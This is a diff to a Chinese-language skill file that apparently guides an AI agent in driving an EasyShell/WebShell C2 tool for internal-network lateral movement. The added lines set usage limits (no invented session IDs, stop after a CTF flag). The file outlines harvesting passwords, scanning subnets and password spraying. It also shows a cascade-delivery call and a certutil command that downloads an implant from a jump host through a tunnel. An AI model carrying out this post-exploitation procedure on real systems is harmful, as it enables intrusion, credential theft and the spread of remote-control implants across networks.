@@ -7,6 +7,10 @@ description: >-
 
 # easyshell-lateral: 内网渗透标准作业流程
 
+> **使用边界（先读）**：EasyShell / WebShell MCP 是**后渗透 C2 管理通道**，不是 ssh / nc / telnet / curl / 浏览器 / 端口扫描器，也不是“测试目标能否连上”的连接器。
+> 只有已取得真实控制权（命令执行 / 主机权限 / 应用或数据库权限，或已连接成功的真实 WebShell）且确需后渗透时才调用；开局侦察、Web/API 请求、PWN 远端交互、常规连接先用原生工具（http_send / curl / exec / pwntools 等）。
+> 会话类工具必须使用 `easyshell_list_clients` 返回的真实在线 UID / `webshell_connect` 返回的 `session_id`；不编造 UID、不反复上线/建监听；经典单点题拿到 Flag 或判题成功即停止后渗透动作。
+
 > **核心逻辑:** 进内网第一步看端口 → 找进程 → 搜配置 → 取密码 → 扫网段 → 喷密码
 >
 > **两条路线:**
@@ -135,7 +139,7 @@ easyshell_cascade_plan(parent_uid="<跳板机uid>", child_host="192.168.80.148")
 
 # 2) 一条龙：建桥 + 开窗 + 父机反向隧道 + 生成投递命令
 #    （控制台同功能：监听管理 → 行内「级联投递」按钮，见 docs/cascade-delivery.md）
-easyshell_cascade_deliver(parent_uid="<跳板机uid>", os_name="windows", arch="amd64")
+easyshell_cascade_deliver(parent_uid="<跳板机uid>", relay_ip="<父机在子机网段的IP，如192.168.32.52>", os_name="windows", arch="amd64")
 
 # 3) 把返回的命令丢到子机命令通道执行（webshell / RCE 回显 / cmd）
 #    certutil -urlcache -split -f "http://<跳板机>:18080/file/w64?proxy=tcp://<跳板机>:10800" ...
